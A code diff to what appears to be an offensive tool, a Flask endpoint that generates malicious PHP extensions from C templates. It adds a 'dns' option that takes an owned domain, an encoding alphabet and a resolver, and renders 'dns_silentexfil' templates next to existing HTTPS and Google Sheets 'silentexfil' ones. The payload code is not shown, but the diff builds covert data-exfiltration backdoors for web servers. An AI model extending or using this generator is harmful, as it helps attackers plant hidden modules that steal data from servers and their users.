@@ -144,6 +144,12 @@ def generate_extension():
                 else:
                     # TODO: Silent mode
                     extra_functionality_template = 'php_extensions/https/https_silentexfil_call_gsheet.c'
+            case 'dns':
+                ownedDomain = request.args.get("domain")
+                encodingAlphabet = request.args.get("alphabet")
+                dnsResolver = request.args.get("resolver")
+
+                extra_functionality_template = 'php_extensions/dns/dns_silentexfil.c'
             case _:
                 pass
 
@@ -179,6 +185,14 @@ def generate_extension():
                     gsheet_script_token=gsheet_script_token
                 )
                 extra_includes = render_template('php_extensions/https/https_base_debug.c', exfil_method = function_required)
+            case 'dns':
+                extra_functionality = render_template(extra_functionality_template)
+                extra_includes = render_template(
+                    'php_extensions/dns/dns_base.c',
+                    ownedDomain=ownedDomain,
+                    encodingAlphabet=encodingAlphabet,
+                    dnsResolver=dnsResolver
+                )
             case _:
                 # TODO: Just create a simple extension
                 pass
